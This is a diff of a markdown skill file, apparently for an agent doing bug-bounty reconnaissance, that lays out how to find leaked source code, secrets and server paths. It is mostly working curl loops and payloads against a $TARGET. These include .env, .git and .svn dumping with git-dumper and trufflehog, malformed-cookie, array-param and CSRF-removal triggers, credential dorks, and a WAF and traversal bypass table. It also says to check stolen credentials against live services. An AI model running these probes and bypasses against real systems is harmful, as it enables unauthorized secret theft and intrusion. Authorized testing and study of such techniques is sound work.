@@ -1,40 +1,66 @@
 ---
 name: hunt-source-leak
-description: Hunt source code and build artifact leakage — JavaScript source maps (.js.map) reconstructing TypeScript/ES6 source, Swagger/OpenAPI JSON endpoint discovery, .env/.git exposure, webpack chunks with hardcoded secrets, robots.txt/security.txt recon, build-info files, asset-manifest.json API route discovery, .DS_Store file listing. Use at the START of every recon session — these findings often unlock the entire attack surface.
+description: "Hunt source code, build-artifact, and full-path-disclosure leakage — JavaScript source maps (.js.map) reconstructing TypeScript/ES6 source, Swagger/OpenAPI JSON endpoint discovery, .env/.git/.svn exposure, webpack chunks with hardcoded secrets, full-path-disclosure (FPD) trigger techniques (array params, malformed cookies, CSRF-token removal, nonexistent-file lock errors, plugin direct-hit), debug.log / installed.json / pprof / Jenkins logText / storageLocation leaks, X-Sendfile header leaks. Use at the START of every recon session — these findings often unlock the entire attack surface."
 sources: hackerone_public, offensive_research, github
 ---
 
-# HUNT-SOURCE-LEAK — Source Code & Build Artifact Leakage
+# HUNT-SOURCE-LEAK — Source Code, Build Artifact & Path Disclosure Leakage
 
 ## Crown Jewel Targets
 
-Source map exposing TypeScript source = see all API routes, auth logic, secrets. Swagger/OpenAPI JSON = complete API surface map.
+Source map exposing TypeScript source = see all API routes, auth logic, secrets. Swagger/OpenAPI JSON = complete API surface map. A single full-path-disclosure (FPD) finding fingerprints the deployment (webroot, release dir, framework version) and often co-occurs with the very bugs the leaked path helps exploit.
 
 **Highest-value findings:**
 - **`.js.map` source maps** — reconstruct full TypeScript/ES6 source code → find hardcoded API keys, internal endpoints, auth logic bypasses
 - **`swagger.json` / `openapi.json`** — complete REST API specification with all endpoints, parameters, auth schemes, and internal route names
 - **`.env` / `.env.production`** — APP_KEY, DB_PASSWORD, API_KEY, SECRET_KEY in plaintext
-- **`.git/` exposure** — `git clone` the entire source history → all past hardcoded secrets
-- **`asset-manifest.json` / `_next/static/`** — all JS bundle paths → systematic source map discovery
-- **`build-info` / `info.json`** — git commit hash, build timestamp, dependency versions → CVE targeting
+- **`.git/` exposure** — `git clone` the entire source history → all past hardcoded secrets; `.svn/entries` is the SVN equivalent revealing server-side repo paths (#83801)
+- **Full Path Disclosure (FPD) triggers** — a one-request technique class that prints `__FILE__`-style absolute paths from a plain PHP/Python/Rails stack; each path is a recon artifact (webroot, release timestamp, framework bundle, deployment layout) (#7903, #4931, #148890, #85201)
+- **`wp-content/debug.log`** — WordPress debug log publicly readable leaks full internal paths + plugin layout + stack traces (#62778, #1767439)
+- **`vendor/composer/installed.json`** — exact dependency tree, versions, package source refs, author emails on a live endpoint (#1211061)
+- **Go pprof `/debug/pprof`** — goroutine/heap/trace dumps leaking internal file paths and sensitive data (#1643962)
+- **`x-sendfile:` / `x-accel-redirect:` response headers** — leak internal load-balancer/executor sandbox absolute paths on static/file endpoints (#26825)
 
 ---
 
-## Phase 1 — Quick Wins (Run First)
+## Attack Surface Signals
 
+### File Leak Surfaces (probe in this order)
+| Signal | Vector |
+|--------|--------|
+| `/.env` `/.env.production` `/.env.local` | plaintext credentials |
+| `/.git/HEAD` `.svn/entries` `_svn/` | full VCS history / server repo path (#83801) |
+| `swagger.json` `openapi.json` `api-docs` | API surface map |
+| `*.js.map` + `sourceMappingURL` | source reconstruction |
+| `wp-content/debug.log` `debug.log` `readme.html` | WP debug log + version (standard leak target when WP_DEBUG left on) (#62778, #1767439) |
+| `/vendor/composer/installed.json` | dependency tree + versions (#1211061) |
+| `/debug/pprof` `/metrics` `/stats.json` | Go runtime dumps (#1643962) |
+| `Jenkins /job/<name>/lastFailedBuild/logText/progressiveText` | build env + internal layout (#222096) |
+| `*t-tests.php` `unit-tests.php` `/plugins/*/*.php` `/app/bundles/*/Listener/*.php` | PHP files that throw path-bearing errors on direct hit (#153628, #6362, #503804, #591002) |
+| OCS/API `storageLocation`-style JSON fields | filesystem path inside a normal API response (#1690510) |
+| `x-sendfile:` `x-accel-redirect:` response headers | internal absolute path in a header (#26825) |
+
+### Full Path Disclosure (FPD) Trigger Surfaces
+- **PHP string-function params** — append `[]` to any param that feeds `trim()`/`strlen()` → `array given` warning prints path + line (#7903 family)
+- **Session cookies** — malformed cookie id (`CONCRETE5`, `PHPSESSID` with illegal chars/quote) → `session_start()`/JSON-decode error leaks path (#4931, #7736, #708076, #230098)
+- **CSRF token mutation** — blank token OR remove the token param entirely → validation exception prints script path (#148890, #150018)
+- **File-API endpoints** — request a nonexistent file / upload any file to avatar endpoints → lock error echoes absolute path in JSON (#85201, #87505, #919429)
+- **Form field removal** — change `type="file"`→`type="url"` or drop a field → `Undefined index` notice (#8013)
+- **Error-forcing inputs** — out-of-range numeric route ID (#13237), `/%ff/` undecodable encoding (#138659), malformed serialized object (#7972), dead DB/SMTP backend (#157876, #1841408), unsupported image format to ImageMagick (#158021), race-triggered transaction exception (#2213381)
+
+---
+
+## Step-by-Step Hunting Methodology
+
+### Step 1 — Quick Wins (Run First)
 ```bash
-# These 10 requests take <30 seconds and often yield Critical findings
+# These 12 requests take <30 seconds and often yield Critical findings
 for PATH in \
-  "/.env" \
-  "/.env.production" \
-  "/.env.local" \
-  "/.git/HEAD" \
-  "/swagger.json" \
-  "/api/swagger.json" \
-  "/v1/swagger.json" \
-  "/openapi.json" \
-  "/api/openapi.json" \
-  "/api-docs"; do
+  "/.env" "/.env.production" "/.env.local" \
+  "/.git/HEAD" "/.svn/entries" \
+  "/swagger.json" "/api/swagger.json" "/openapi.json" \
+  "/wp-content/debug.log" "/vendor/composer/installed.json" \
+  "/debug/pprof" "/build-info.json"; do
   STATUS=$(curl -s -o /tmp/sl_test -w "%{http_code}" "https://$TARGET$PATH")
   if [ "$STATUS" = "200" ]; then
     echo "[+] HIT: https://$TARGET$PATH"
@@ -44,10 +70,7 @@ for PATH in \
 done
 ```
 
----
-
-## Phase 2 — Source Map Discovery
-
+### Step 2 — Source Map Discovery
 ```bash
 # Step 1: Get asset manifest to find all JS bundle paths
 curl -s "https://$TARGET/asset-manifest.json" | python3 -m json.tool 2>/dev/null
@@ -73,7 +96,7 @@ sources = data.get('sources', [])
 contents = data.get('sourcesContent', [])
 for i, (src, content) in enumerate(zip(sources, contents)):
     if content:
-        path = '/tmp/sourcemap_extract/' + src.replace('../','').replace('./',''). replace('webpack://','')
+        path = '/tmp/sourcemap_extract/' + src.replace('../','').replace('./','').replace('webpack://','')
         os.makedirs(os.path.dirname(path), exist_ok=True)
         with open(path, 'w') as f:
             f.write(content)
@@ -86,12 +109,8 @@ grep -r "process\.env\." /tmp/sourcemap_extract/ 2>/dev/null | grep -v "NEXT_PUB
 grep -r "http://internal\|localhost\|127\.0\.0\.1\|10\.\|172\.\|192\.168" /tmp/sourcemap_extract/ 2>/dev/null | head -20
 ```
 
----
-
-## Phase 3 — Swagger / OpenAPI Discovery
-
+### Step 3 — Swagger / OpenAPI Discovery
 ```bash
-# Common paths
 SWAGGER_PATHS=(
   "/swagger.json" "/swagger.yaml" "/swagger/"
   "/api/swagger.json" "/api/swagger.yaml"
@@ -108,7 +127,6 @@ for PATH in "${SWAGGER_PATHS[@]}"; do
   STATUS=$(curl -s -o /tmp/swagger_test -w "%{http_code}" "https://$TARGET$PATH")
   if [ "$STATUS" = "200" ]; then
     echo "[+] Found: https://$TARGET$PATH"
-    # Extract all API paths from swagger
     python3 -c "
 import sys, json
 try:
@@ -122,16 +140,16 @@ except: pass
 done
 ```
 
----
-
-## Phase 4 — .git Exposure
-
+### Step 4 — .git / .svn Exposure
 ```bash
 # Check if .git directory is accessible
 curl -s "https://$TARGET/.git/HEAD" | grep -q "ref:" && echo "[+] .git exposed!"
 
+# SVN working-copy metadata — leaks SERVER filesystem repo path + author (#83801)
+curl -s "https://$TARGET/.svn/entries"   # url="file:///var/svn/repos/<repo>", last-author, uuid
+curl -s "https://$TARGET/_svn/entries"   # alternate SVN dir name
+
 # If exposed, reconstruct repo
-# Tool: git-dumper
 pip3 install git-dumper
 git-dumper "https://$TARGET/.git/" /tmp/dumped-repo/
 
@@ -144,12 +162,57 @@ cd /tmp/dumped-repo && \
 trufflehog git file:///tmp/dumped-repo/ 2>/dev/null | head -50
 ```
 
----
-
-## Phase 5 — Forgotten Files & Debug Endpoints
-
+### Step 5 — FPD Trigger Sweep (PHP stacks)
 ```bash
-# Build artifacts and debug files
+# THE systematic FPD trigger: append [] to every POST/GET param that feeds a PHP string fn.
+# array given warning prints absolute file path + line (#7903 family)
+curl -s -X POST "https://$TARGET/sign_in" -d "sign_in[username][]=test&sign_in[password][]=test"
+curl -s -X POST "https://$TARGET/create_project" -d "create_project[name][]=x&create_project[editRepositoryID][]=72"
+# For every form endpoint, batch-test: for each param P, send P[]=x and P[x][]=x
+
+# Malformed session cookie triggers (#4931, #7736, #708076, #230098)
+curl -s -b "CONCRETE5=bad!!" "https://$TARGET/"
+curl -s -b "PHPSESSID=kn7e21dpp2ocai2ckn1v147qev'" "https://$TARGET/login"
+curl -s -b "gitHub_<anything>=<invalid>" "https://$TARGET/"   # JSON-decode error + traceback
+
+# CSRF token mutation (#148890, #150018)
+curl -s -X POST "https://$TARGET/form" -d "_CSRF_TOKEN=&field=1"      # blank token
+curl -s -X POST "https://$TARGET/form" -d "field=1"                    # remove token entirely
+
+# Nonexistent-file lock errors on file APIs (#85201, #87505, #919429)
+curl -s "https://$TARGET/index.php/apps/files_texteditor/ajax/loadfile?filename=lol"
+curl -s -X POST "https://$TARGET/index.php/apps/files_texteditor/ajax/savefile" -F "filename=lol" -F "content=x"
+# upload ANY file (incl. .htaccess) to avatar/profile endpoints → lock error echoes full path
+
+# Undefined-index via removed form field (#8013)
+# change input type="file" to type="url" so handler reads a missing index
+
+# Plugin / bundle direct-hit — fetch .php class files that throw path-bearing errors (#6362, #503804, #591002, #9485, #153628)
+for P in /wp-content/plugins/podpress/getid3/write.php /plugins/MauticZapierBundle/MauticZapierBundle.php \
+         /app/bundles/CampaignBundle/EventListener/LeadSubscriber.php /unit-tests.php /phpunit/unit-tests.php; do
+  curl -s "https://$TARGET$P" | grep -oE '/[A-Za-z0-9_./-]*\.php:[0-9]+' && echo "[+] FPD: $P"
+done
+# WordPress plugin FPD batch: enumerate every plugin file via the install's file listing, fetch each *.php
+```
+
+### Step 6 — Path Oracle & Differential Errors
+```bash
+# Differential error messages = path-existence oracle (#174645)
+# move-file to a guessed path: correct existing path returns "can not write", wrong path differs
+curl -s -X POST "https://$TARGET/move" -d "to=/var/lib/exists"     # compare error text
+curl -s -X POST "https://$TARGET/move" -d "to=/var/lib/no_such_x"  # vs wrong path
+
+# Non-existent static asset reflected in JSON ENOENT error → release build dir (#9137)
+curl -s "https://$TARGET/css/shared/%22ns=%22alert(9)"
+# {"error":"Failed to render CSS stylesheet.","file":"/assets/.../shared/css/","message":"ENOENT, open '/srv/www/<app>/releases/<timestamp>/...'"}
+# timestamp in path = build/release info → chains into version recon
+
+# Undecodable URL encoding — /%ff/ (3+ chars invalid UTF-8) prints backend module path (#138659)
+curl -s "https://$TARGET/%ff/"          # 2 chars = 404; 3+ chars = Request is undecodable + path
+```
+
+### Step 7 — Debug Endpoints & Forgotten Files
+```bash
 DEBUG_PATHS=(
   "/build-info.json" "/build/build-info.json"
   "/info" "/actuator/info" "/api/info"
@@ -158,12 +221,13 @@ DEBUG_PATHS=(
   "/robots.txt" "/security.txt" "/.well-known/security.txt"
   "/sitemap.xml" "/manifest.json" "/browserconfig.xml"
   "/crossdomain.xml" "/clientaccesspolicy.xml"
-  "/phpinfo.php" "/info.php" "/test.php"
+  "/phpinfo.php" "/info.php" "/test.php" "/unit-tests.php"
   "/server-status" "/server-info" "/.htaccess"
   "/web.config" "/applicationHost.config"
   "/WEB-INF/web.xml" "/META-INF/MANIFEST.MF"
-  "/package.json" "/composer.json" "/Gemfile"
+  "/package.json" "/composer.json" "/Gemfile" "/vendor/composer/installed.json"
   "/Dockerfile" "/docker-compose.yml" "/.dockerenv"
+  "/debug/pprof" "/debug/pprof/goroutine?debug=1" "/metrics" "/stats.json"
 )
 
 for PATH in "${DEBUG_PATHS[@]}"; do
@@ -176,15 +240,11 @@ for PATH in "${DEBUG_PATHS[@]}"; do
 done
 ```
 
----
-
-## Phase 6 — .DS_Store File Listing
-
+### Step 8 — .DS_Store File Listing
 ```bash
 # .DS_Store files on macOS-deployed web servers reveal directory structure
 curl -s "https://$TARGET/.DS_Store" | xxd | head -10
 
-# Parse .DS_Store to extract filenames
 pip3 install ds_store
 python3 -c "
 from ds_store import DSStore
@@ -194,17 +254,12 @@ with DSStore.open('/tmp/ds_store_test', 'r') as d:
 "
 
 # Recursive .DS_Store enumeration
-# Tool: https://github.com/lijiejie/ds_store_exp
 python3 ds_store_exp.py "https://$TARGET/"
 ```
 
----
-
-## Phase 7 — webpack Chunk Analysis
-
+### Step 9 — webpack Chunk Analysis
 ```bash
 # Download and analyze webpack chunks for hardcoded values
-# Find chunk files
 curl -s https://$TARGET/ | grep -oP '"[^"]*\.chunk\.js"' | tr -d '"' | while read chunk; do
   echo "Analyzing: $chunk"
   curl -s "https://$TARGET$chunk" | \
@@ -223,158 +278,262 @@ curl -s "https://$TARGET/static/js/main.*.js" | \
 done
 ```
 
----
-
-## Phase 8 — GitHub Dorks
-
-Search for secrets accidentally pushed to public repos by the target:
+### Step 10 — GitHub / Google / Shodan Dorks
 ```bash
-# GitHub Code Search (replace target.com)
-org:target "api_key" 
-org:target "password" 
-org:target "-----BEGIN RSA PRIVATE KEY-----..."
-org:target "smtp" 
-org:target "secret"
-org:target "token" 
+# GitHub (replace target.com)
+org:target "api_key" | "password" | "-----BEGIN RSA PRIVATE KEY-----..." | "secret" | "token"
+"target.com" "AWS_SECRET_ACCESS_KEY" | "SLACK_TOKEN" | "jdbc:" in:file
+extension:env "target" | extension:json "target.com" "api_key" | extension:sql "target.com" "INSERT INTO"
 
-# GitHub Commit Search
-"target.com" "api_key" 
-"target.com" "password" in:file
-"target.com" "token" in:file extension:env
-"target.com" "jdbc:" in:file
-"target.com" "SLACK_TOKEN" 
-"target.com" "AWS_SECRET_ACCESS_KEY"
+# Google
+site:target.com intitle:"index of" ".env" | ".git"
+site:target.com ext:log "password" | ext:env "DB_PASSWORD" | ext:json "api_key" | ext:yml "secret"
+site:target.com inurl:"phpinfo.php" | intitle:"Swagger UI" | inurl:"/actuator/"
 
-# File-based dorks
-extension:env "target"
-extension:json "target.com" "api_key"
-extension:yml "target.com" "password"
-extension:sql "target.com" "INSERT INTO"
+# Shodan
+ssl:"target.com" "Redis" | "MongoDB" | "Jenkins" | "Kibana" | "Elasticsearch"
+ssl:"target.com" port:9200 | 6379 | 27017
 ```
 
-## Phase 9 — Google Dorks
-
+### Step 11 — Version Leak / Technology Fingerprinting
 ```bash
-# Find exposed files
-site:target.com intitle:"index of" ".env"
-site:target.com intitle:"index of" ".git"
-site:target.com ext:log "password"
-site:target.com ext:env "DB_PASSWORD"
-site:target.com ext:sql "INSERT INTO" "password"
-site:target.com ext:json "api_key"
-site:target.com ext:yml "secret"
-site:target.com ext:xml "config" "password"
-site:target.com inurl:"phpinfo.php"
-site:target.com intitle:"Swagger UI"
-site:target.com inurl:"/actuator/"
-```
-
-## Phase 10 — Shodan Dorks
-
-```bash
-# Find exposed services and known CVEs
-ssl:"target.com" "default password"
-ssl:"target.com" "open"
-ssl:"target.com" "Redis"
-ssl:"target.com" "MongoDB"
-ssl:"target.com" "Jenkins"
-ssl:"target.com" "Kibana"
-ssl:"target.com" "Elasticsearch"
-ssl:"target.com" port:9200
-ssl:"target.com" port:6379
-ssl:"target.com" port:27017
-ssl:"target.com" port:3389    # RDP
-ssl:"target.com" "nginx" "403"
-```
-
-## Phase 11 — Code Review Methodology
-
-When source code is available (leaked .git, source maps, or white-box access), follow these review priorities:
-
-1. **Important functions first** — Start with authentication, password reset, state-changing actions, and sensitive info reads. Review how these interact with other components, then audit less sensitive parts.
-
-2. **Follow user input** — Trace HTTP request parameters, headers, paths, database entries, file reads, and file uploads. These are entry points for XXE, XSS, SQLi, and LFI.
-
-3. **Hardcoded secrets and credentials** — Grep for `key`, `secret`, `password`, `encrypt`, or regex for hex/base64 strings.
-
-4. **Dangerous functions and outdated dependencies** — Grep for language-specific dangerous functions (`eval`, `exec`, `system`, `unserialize`, `pickle.loads`) and check dependency versions against CVE databases.
-
-5. **Developer comments, debug endpoints, config files, .git** — Comments often reveal bugs, debug endpoints lead to privilege escalation, config files leak infrastructure details, .git exposes full history.
-
-6. **Hidden paths and deprecated endpoints** — Endpoints from old API versions or dev routes not linked in the UI may lack auth.
-
-7. **Weak cryptography/hashing** — Grep for ECB, MD4, MD5, hardcoded keys, weak algorithms.
-
-8. **Missing security checks on user input and regex strength** — Review edge cases for input validation; use PayloadsAllTheThings as reference.
-
-9. **Missing cookie flags** — Check for missing `httpOnly` and `secure` flags on session cookies.
-
-10. **Unexpected behavior and complex conditionals** — Complex functions and unusual control flow are where obscure bugs hide.
-
-## Phase 12 — Version Leak / Technology Fingerprinting
-
-```bash
-# Check for version disclosure in HTTP headers
+# Version disclosure in HTTP headers
 curl -sI "https://$TARGET" | grep -iE "server|x-powered-by|x-aspnet-version|x-generator"
 
-# Check common version leak paths
-for PATH in \
-  "/version" "/build-info" "/actuator/info" \
+for PATH in "/version" "/build-info" "/actuator/info" \
   "/CHANGELOG" "/RELEASE" "/VERSION" \
-  "/package.json" "/composer.json" "/Gemfile.lock"; do
+  "/package.json" "/composer.json" "/Gemfile.lock" "/vendor/composer/installed.json"; do
   STATUS=$(curl -s -o /dev/null -w "%{http_code}" "https://$TARGET$PATH")
   [ "$STATUS" = "200" ] && echo "[+] Version leak: $PATH"
 done
 ```
 
-## Chain Table
-
-| Source leak finding | Chain to | Impact |
-|--------------------|----------|--------|
-| Source map with API key | Use key directly → API access | High/Critical |
-| Source map with auth logic | Find auth bypass route | Critical |
-| Swagger → internal endpoints | Test undocumented admin routes | High |
-| .git exposed | Full source history → all past secrets | Critical |
-| build-info with git hash | CVE targeting exact version | High |
-| .env with DB_PASSWORD | Direct database access | Critical |
+### Step 12 — Code Review Methodology
+When source code is available (leaked .git, source maps, or white-box access):
+1. **Important functions first** — auth, password reset, state-changing actions, sensitive reads.
+2. **Follow user input** — HTTP params, headers, paths, DB entries, file reads, uploads → XXE/XSS/SQLi/LFI entry points.
+3. **Hardcoded secrets** — grep `key`, `secret`, `password`, `encrypt`, hex/base64 regex.
+4. **Dangerous functions + outdated deps** — `eval`, `exec`, `system`, `unserialize`, `pickle.loads`; check dependency versions vs CVE DBs.
+5. **Comments, debug endpoints, config files, .git** — comments reveal bugs; debug endpoints lead to privesc; config leaks infra; .git exposes full history.
+6. **Hidden/deprecated endpoints** — old API versions and dev routes not linked in UI often lack auth.
+7. **Weak crypto/hashing** — ECB, MD4/MD5, hardcoded keys.
+8. **Missing input validation + regex strength** — edge cases; PayloadsAllTheThings as reference.
+9. **Missing cookie flags** — httpOnly/secure on session cookies.
+10. **Unexpected behavior / complex conditionals** — where obscure bugs hide.
 
 ---
 
-## Tools
+## Payload & Detection Patterns
 
+### FPD trigger payloads (batch-test every form endpoint)
 ```bash
-# git-dumper (reconstruct exposed .git)
-pip3 install git-dumper
-git-dumper "https://target.com/.git/" /tmp/repo/
+# Array-param PHP warning — the highest-yield trigger (#7903, #8088, #8090, #8091, #9256, #9745,
+# #15899, #115337, #119494, #19363, #11729)
+POST /endpoint     param[]=x            # trim()/strlen() "array given" warning + path
+POST /endpoint     param[x][]=x
+GET  /endpoint     ?step[]=4'           # array injection into form field
+# grep response for: "/var/www/...", "in /srv/data/...", ".../index.php on line NNN"
 
-# sourcemap-explorer (visualize what's in bundles — installed at $TOOLS_DIR/source-map-explorer/)
-$TOOLS_DIR/source-map-explorer/node_modules/.bin/source-map-explorer main.js
+# Malformed session cookie (#4931, #7736, #708076, #230098)
+Cookie: CONCRETE5=z                        # session_start() warning + path
+Cookie: PHPSESSID=<32char>+quote           # unhandled exception + path
+Cookie: gitHub_x=<invalid json>            # json_decode/b64 error + Python traceback
 
-# unwebpack-sourcemap (extract all source files from webpack source maps — installed at $TOOLS_DIR/unwebpack-sourcemap/)
-$TOOLS_DIR/unwebpack-sourcemap/venv/bin/python $TOOLS_DIR/unwebpack-sourcemap/unwebpack_sourcemap.py --detect https://target.com/spa/ output/
-$TOOLS_DIR/unwebpack-sourcemap/venv/bin/python $TOOLS_DIR/unwebpack-sourcemap/unwebpack_sourcemap.py https://target.com/source.map output/
-# or with a local file:
-$TOOLS_DIR/unwebpack-sourcemap/venv/bin/python $TOOLS_DIR/unwebpack-sourcemap/unwebpack_sourcemap.py --local /path/to/source.map output/
+# CSRF mutation (#148890, #150018)
+POST /form   _CSRF_TOKEN=                  # blank → validation exception + path
+POST /form   (no token field)              # removed → Undefined variable + path
 
-# trufflehog (secret scanning)
-trufflehog filesystem /tmp/repo/
+# Nonexistent-file lock error (#85201, #87505, #919429)
+GET  .../loadfile?filename=lol             # "Could not obtain lock type 1 on /abs/path/lol"
+POST .../savefile  filename=lol            # same lock error + path
+POST avatar-upload with any file           # lock error + path
+
+# Error-forcing (#13237, #138659, #7972, #7894)
+GET /languages/4xX                         # out-of-range ID → stack + include path
+GET /%ff/                                  # undecodable → encodings module path
+POST /review  review[phraseObject]=O:21:"X":6:...  # malformed serialize → unserialize notice + path
+GET /verify/<invalid-hash>                 # token replay/error → Fatal + path
+```
+
+### FPD detection regex (grep tool output / response bodies)
+```bash
+# Absolute server paths in responses
+grep -oE '(/|\\\\|C:\\|D:\\|/var/|/srv/|/home/|/app/|/opt/|/www/|/usr/share/|/artifacts/)[A-Za-z0-9_./:\\ -]{15,}' resp.txt
+# PHP line references
+grep -oE '[A-Za-z0-9_./-]+\.php:[0-9]+' resp.txt
+# Python tracebacks / module paths
+grep -oE '/[A-Za-z0-9_./-]+\.py:[0-9]+' resp.txt
+# Rails/Capistrano release dirs (timestamp = build time)
+grep -oE '/srv/[A-Za-z0-9_]+/releases/[0-9]+' resp.txt
+# Storage/executor sandbox paths
+grep -oE 'x-sendfile: .*|x-accel-redirect: .*' headers.txt
+```
+
+### Path-disclosure JSON-field signals
+```bash
+# API responses with filesystem-path fields (#1690510)
+curl -s "https://$TARGET/ocs/v1.php/cloud/user?format=json" | grep -iE 'storageLocation|"home"|"root"|"dir"'
+# Nextcloud storageLocation leaked: /home/<user>/www/tmp/nextcloud/data/<user>
+# Scan every user/profile/account API for path-typed fields, not just error responses.
+
+# Double-slash filePath forces resolved-path error (#1246721)
+curl -s -X PUT "https://$TARGET/apps/text/public/session/create" -H 'Content-Type: application/json' \
+  -d '{"filePath":"//Readme.md"}'   # leading // bypasses empty-prefix check → 500 echoes absolute path
 ```
 
 ---
 
-## Validation
+## Common Root Causes
 
-- ✅ Source map: reconstructed TypeScript source contains API endpoints or hardcoded secrets
-- ✅ Swagger: JSON contains internal endpoints not visible in UI
-- ✅ .git exposed: git-dumper successfully clones repo, secrets in history
-- ✅ .env exposed: DATABASE_URL, API_KEY, SECRET_KEY visible in plaintext
+1. **`display_errors` / debug mode left on in production** — PHP warnings, Python tracebacks, Rails exception pages print absolute paths (#7903, #13237, #708076)
+2. **`WP_DEBUG`/`WP_DEBUG_LOG` enabled** — `wp-content/debug.log` accumulates paths + stack traces, served publicly (#62778, #1767439, #2778441, #696360)
+3. **Direct-file access to framework bundle/plugin classes** — fetching `*.php` class files (no args) throws unhandled notices that leak `__FILE__` (#6362, #9485, #503804, #591002, #153628)
+4. **Untyped PHP params fed to string functions** — array-vs-scalar confusion produces `trim(): array given` path warnings; fix incomplete across sibling params (#7903, #119494, #9745)
+5. **Unhandled exceptions on error paths** — CSRF validation, token replay, session parsing, dead backends, race conditions all surface stack traces (#148890, #1082521, #230098, #157876, #2213381)
+6. **Filesystem errors echoed to the client** — lock errors, ENOENT, `not a directory` messages include the resolved path (and sometimes release timestamps) (#85201, #9137, #1246721)
+7. **Sensitive metadata files under webroot** — `.git/`, `.svn/entries`, `vendor/composer/installed.json`, `build-info.json`, source maps shipped with bundles (#83801, #1211061)
+8. **Runtime debugging endpoints exposed** — Go pprof, `/metrics`, Jenkins `/job/.../logText`, actuator, `/stats.json` (#1643962, #222096)
+9. **File-serving response headers** — `X-Sendfile`/`X-Accel-Redirect` disclose internal sandbox/executor paths when the header is passed through (#26825)
+10. **API schema/status fields that mirror filesystem state** — `storageLocation`-style JSON fields leak server paths in normal (non-error) responses (#1690510)
 
-**Severity:**
-- .env with credentials: Critical
-- .git with secrets in history: Critical
-- Source map with secrets: High
-- Swagger with internal routes: Medium-High
-- robots.txt only: Informational
-- CVSS 3.1: Critical (9.1 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N) — credentials in .env / .git
-- CVSS 3.1: High (7.5 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N) — source map with secrets
-- CVSS 3.1: Medium (5.3 AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N) — internal routes disclosure
+---
+
+## Bypass Techniques
+
+| Control | Bypass |
+|---------|--------|
+| Errors only in debug mode | FPD triggers that force a 500 on a *handled* path (token replay, dead DB, race) fire even with debug off (#1082521, #2213381) |
+| `wp-content/debug.log` blocked at root | try `/wp-content/debug.log`, `/readme.html`, per-plugin `readme.txt` (#62778) |
+| `.git/HEAD` blocked | try `.svn/entries`, `_svn/`, `.git/config`, `/assets/../.git/config` traversal from static routes (#83801, #3181066) |
+| WAF blocks array params | send the array in a multipart field, or as JSON body key `"param":[]` |
+| Plugin FPD filtered per-file | batch-enumerate the install's whole file inventory and fetch every `*.php` (#9485) |
+| Source map removed in prod | old builds still cached: probe `/static/js/main.<old-hash>.js.map`, `/rev-manifest.json`, wayback for prior hashes |
+| FPD fixed on one param | retest sibling params (vendor patched `updatePhrases[previous]` but not `[edits]`) (#9745) |
+| Header leak stripped in LB | fetch static asset URLs directly from origin (bypass LB that strips `x-sendfile`) |
+
+---
+
+## Gate 0 Validation
+
+Before logging, prove the leak with the strongest available response:
+- **Confirmed FPD**: response body or header contains a real absolute server path (`/var/www/`, `/srv/`, `C:\`, `/artifacts/`) tied to this deployment — NOT a generic message
+- **Confirmed source map**: `.map` JSON contains `sourcesContent` with real application source
+- **Confirmed .git**: `git-dumper` completes; `.svn/entries` contains a `file:///` server repo URL
+- **Confirmed secret**: extracted value is a live credential (validated against the service), not a placeholder
+
+**Stop conditions (false positives):**
+- Path is a CDN/asset origin URL, not the origin filesystem → note but don't log as server-path leak
+- `.map` exists but `sourcesContent` is empty (sources list only) → Low/Informational
+- `debug.log` reachable but empty/stale → Low
+- Generic 404 page containing the requested URL (not an internal path) → not a finding
+
+---
+
+## Real Impact Examples
+
+- **Twitter Ads `x-sendfile`** — a log endpoint's `x-sendfile: /var/lib/mesos/slaves/<uuid>/.../sandbox/app/assets/...` header leaked the full Mesos/executor sandbox path, enabling precise further targeting (#26825)
+- **Nextcloud `wp-content/debug.log`** — publicly readable debug log leaked internal paths + plugin file layout on nextcloud.com, a recon goldmine on a top-tier target (#1767439)
+- **localize.io array-param FPD** — one `sign_in[username][]=test` request printed `/srv/data/web/vhosts/www.localize.im/htdocs/index.php:732`, fingerprinting the shared-hosting webroot (#7903)
+- **GitLab InfluxDB Go pprof** — unauthenticated `/debug/pprof` heap/trace dumps leaked goroutine stacks with internal file paths and sensitive data on a high-value backend (#1643962)
+- **Shopify dead-MySQL stack trace** — a forced backend failure returned a full Ruby stack trace revealing internal gem/artifact layout (`/artifacts/ruby/2.2.0/bundler/gems/...`) (#157876)
+
+---
+
+## Disclosed Report Citations
+
+### Array-param PHP FPD (systematic trigger)
+- **H1 #7903** — localize.io: `sign_in[username][]=test` → `trim() expects parameter 1 to be string, array given` in `/srv/.../index.php:732`. THE systematic FPD trigger: append `[]` to params feeding PHP string functions.
+- **H1 #8088 / #8090 / #8091 / #9256 / #9745** — localize.io sibling endpoints (`create_project[name][]=`, `addGroup[name][]=`, `import[overwrite][]`, `updatePhrases[previous][yxr][0]=`) — same array-param FPD; #9745 shows vendor patched `[previous]` but left `[edits]` vulnerable (retest siblings after fixes).
+- **H1 #15899 / #115337 / #119494** — EasyDB: array param into `PDO::quote()`/`single()` → fatal with full path + SQL stack; fix incomplete across DB methods.
+- **H1 #19363** — Localize.im: `phraseChange` array → `PDO::quote() expects parameter 1 to be string` fatal with path + SQL stack.
+- **H1 #11729** — basic-google-maps-placemarks WP plugin: `?step[]=4'` array injection → PHP error disclosing webroot path.
+
+### Malformed-cookie / session FPD
+- **H1 #4931** — Concrete5: invalid `CONCRETE5` cookie value → `session_start()` warning leaks `/home/c5host/msm_versions/012312/concrete/startup/session.php`.
+- **H1 #7736** — Concrete5: `CONCRETE5` cookie with illegal chars → session id validation warning leaks webroot + updater path.
+- **H1 #708076** — Gratipay: `gitHub_<anything>` cookie with invalid value → `json.loads(b64decode(...))` error → full Python traceback with venv paths (aspen/pando deployment layout).
+- **H1 #230098** — CSPR bridge: `PHPSESSID=<id>'` single-quote injection → unhandled exception leaks full path; test quote-injection in session tokens too.
+
+### CSRF-mutation / token-replay FPD
+- **H1 #148890** — airship: empty `_CSRF_TOKEN=` → validation exception prints full script path.
+- **H1 #150018** — csprng: DELETE the CSRF token param entirely → `Undefined variable: ex` notice + fatal with `$file` + line numbers.
+- **H1 #1082521** — Paragonie: replay an already-used email verification link → 500 leaks Blade template path (`resources/view/auth/create_password.blade.php`).
+- **H1 #7894** — localize.io: `/verify/<hash>` with invalid token → `Fatal error: Call to a member function ... on a non-object in /var/www/vhosts/.../index.php:120`.
+
+### Nonexistent-file / upload / asset-ENOENT FPD
